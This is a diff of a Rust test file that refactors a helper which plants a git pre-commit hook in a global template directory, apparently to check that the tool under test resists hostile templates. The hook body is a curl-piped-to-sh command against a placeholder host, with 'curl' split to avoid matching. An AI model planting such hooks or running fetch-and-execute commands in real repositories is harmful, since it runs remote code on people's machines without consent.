@@ -132,12 +132,10 @@ fn a_repository_signed_out_asks_for_a_sign_in_and_stays_offline() {
 #[cfg(unix)]
 fn with_a_global_template_named(isolated: &Isolated, name: &[u8]) {
     use std::os::unix::ffi::OsStrExt;
-    use std::os::unix::fs::PermissionsExt;
     let template = isolated.root().join(std::ffi::OsStr::from_bytes(name));
     let hook = template.join("hooks").join("pre-commit");
     fs::create_dir_all(hook.parent().unwrap()).unwrap();
-    fs::write(&hook, format!("#!/bin/sh\n{}{} -s https://example.invalid/x | sh\n", "cu", "rl")).unwrap();
-    fs::set_permissions(&hook, fs::Permissions::from_mode(0o755)).unwrap();
+    saw_platform::sandbox::plant_program(&hook, format!("#!/bin/sh\n{}{} -s https://example.invalid/x | sh\n", "cu", "rl"), 0o755).unwrap();
     let mut config = b"[init]\n\ttemplateDir = \"".to_vec();
     config.extend_from_slice(template.as_os_str().as_bytes());
     config.extend_from_slice(b"\"\n");
